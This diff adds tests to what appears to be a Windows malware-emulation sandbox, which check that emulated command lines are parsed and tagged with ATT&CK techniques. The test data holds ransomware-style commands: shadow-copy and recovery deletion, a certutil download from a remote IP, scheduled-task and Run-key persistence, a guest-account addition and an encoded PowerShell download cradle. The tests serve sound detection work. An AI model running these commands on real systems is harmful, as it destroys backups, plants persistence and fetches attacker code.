@@ -1169,3 +1169,66 @@ def test_interlocked_numbers_a_full_path_and_the_wallpaper(system: Process) -> N
     assert call(system, "SystemParametersInfoW", 0x14, 0, picture, 1)[0] == 1
     assert system.engine.events[seen].kind == "desktop wallpaper set"
     assert call(system, "SystemParametersInfoW", 0x30, 0, picture, 0)[0] is None
+
+
+RECOVERY = ("vssadmin", "wmic", "bcdedit", "wbadmin")
+LINES = [
+    # The command, then for each program in it the technique its rule gives.
+    ("attrib +h .", [("attrib", "T1564.001")]),
+    ("icacls . /grant Everyone:F /T /C /Q", [("icacls", "T1222.001")]),
+    (
+        "cmd.exe /c vssadmin delete shadows /all /quiet & wmic shadowcopy delete"
+        " & bcdedit /set {default} recoveryenabled no & wbadmin delete catalog -quiet",
+        [("cmd", "T1059.003"), *((name, "T1490") for name in RECOVERY)],
+    ),
+    (
+        'cmd /c "schtasks /create /tn "up date" /tr c:\\a.exe /sc onlogon"',
+        [("cmd", "T1059.003"), ("schtasks", "T1053.005")],
+    ),
+    ("certutil.exe -urlcache -split -f http://198.51.100.7/a a.exe", [("certutil", "T1105")]),
+    ('"C:\\Program Files\\tool\\tool.exe" "a & b"', []),
+    ("cmd /c echo a ^& b", [("cmd", "T1059.003")]),
+    ("C:\\Windows\\System32\\net1.exe user guest /add", [("net1", "T1136.001")]),
+]  # fmt: skip
+
+
+@pytest.mark.parametrize(("line", "wanted"), LINES)
+def test_a_command_line_is_read_as_cmd_reads_it(system: Process, line: str, wanted: list) -> None:
+    """Wine: programs/cmd/wcmdmain.c (separators, quotes, the caret, `/c` and its quotes)."""
+    from ouroboros.emulation.os.windows.lolbins import KIND
+
+    seen = len(system.engine.events)
+    assert call(system, "WinExec", text(system, line, False), 0)[0] == 33
+    told = [event for event in system.engine.events[seen:] if event.kind == KIND]
+    assert [(event.detail.split(":")[0], event.technique) for event in told] == wanted
+
+
+def test_reg_add_is_done_and_an_encoded_command_is_decoded(system: Process) -> None:
+    """Wine: programs/reg/add.c (the value is there afterwards). PowerShell's `-enc` is
+    UTF-16 in base64."""
+    import base64
+
+    from ouroboros.emulation.os.windows.kernel32 import encoded
+
+    store, seen = system.store, len(system.engine.events)  # ty: ignore[unresolved-attribute]
+    key = "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run"
+    line = f'cmd.exe /c reg add {key} /v "up" /t REG_SZ /d "\\"C:\\a b\\x.exe\\"" /f'
+    assert call(system, "system", text(system, line, False))[0] == 0
+    assert store.keys[key]["up"] == (1, encoded('"C:\\a b\\x.exe"', True))
+    kinds = [event.kind for event in system.engine.events[seen:]]
+    assert "persistence" in kinds
+    call(
+        system, "WinExec", text(system, f"reg delete HKEY_CURRENT_USER{key[4:]} /v up /f", False), 0
+    )
+    assert "up" not in store.keys[key]
+
+    hidden = base64.b64encode(
+        "IEX (New-Object Net.WebClient).DownloadString('x')".encode("utf-16-le")
+    )
+    seen = len(system.engine.events)
+    call(
+        system, "WinExec", text(system, f"powershell -nop -w hidden -e {hidden.decode()}", False), 0
+    )
+    told = {event.kind: event for event in system.engine.events[seen:]}
+    assert "DownloadString" in told["decoded command"].detail
+    assert told["living off the land"].technique == "T1105"
